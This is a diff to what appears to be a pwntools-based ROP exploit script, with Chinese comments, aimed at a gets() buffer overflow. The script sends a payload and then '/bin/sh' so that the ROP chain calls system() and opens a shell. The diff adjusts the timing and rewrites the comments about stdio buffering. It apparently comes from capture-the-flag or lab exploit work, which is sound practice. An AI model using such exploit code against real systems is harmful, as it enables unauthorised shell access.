@@ -108,7 +108,7 @@ def main() -> int:
         "--delay",
         type=float,
         default=0.3,
-        help="发送第二个输入行/验证命令前的等待秒数，避开 gets 的 stdio 预读",
+        help="发送 /bin/sh 后、验证命令前的等待秒数（避开父进程 stdio 缓冲）",
     )
     args = parser.parse_args()
 
@@ -150,15 +150,16 @@ def main() -> int:
             print(f"[!] 发送 payload 失败（进程可能已退出）：{exc}", file=sys.stderr)
             return 1
 
-        # 等待 main 的 gets 消费 payload 并返回，再让 ROP 中的 gets 读取
-        # 第二个输入行；否则第二个输入行可能被 main 的 stdio 缓冲预读。
-        time.sleep(args.delay)
+        # 两次 gets 在同一进程、同一 stdin FILE 中：第二行即使被 main 的
+        # gets 预读，也留在该 FILE 缓冲区，ROP 中的 gets 会接着读。
         try:
             io.sendline(b"/bin/sh")
         except (EOFError, OSError) as exc:
             print(f"[!] 发送 /bin/sh 失败（进程可能已退出）：{exc}", file=sys.stderr)
             return 1
-        time.sleep(args.delay)  # 等待 ROP gets 写入 buf2 并进入 system
+        # 等 ROP gets 消费第二行并进入 system 后再发验证命令。system() 会
+        # fork/exec 子 shell，父进程 stdio 缓冲中的命令不会被子进程看到。
+        time.sleep(args.delay)
 
         if args.check:
             if run_check(io, args.timeout):
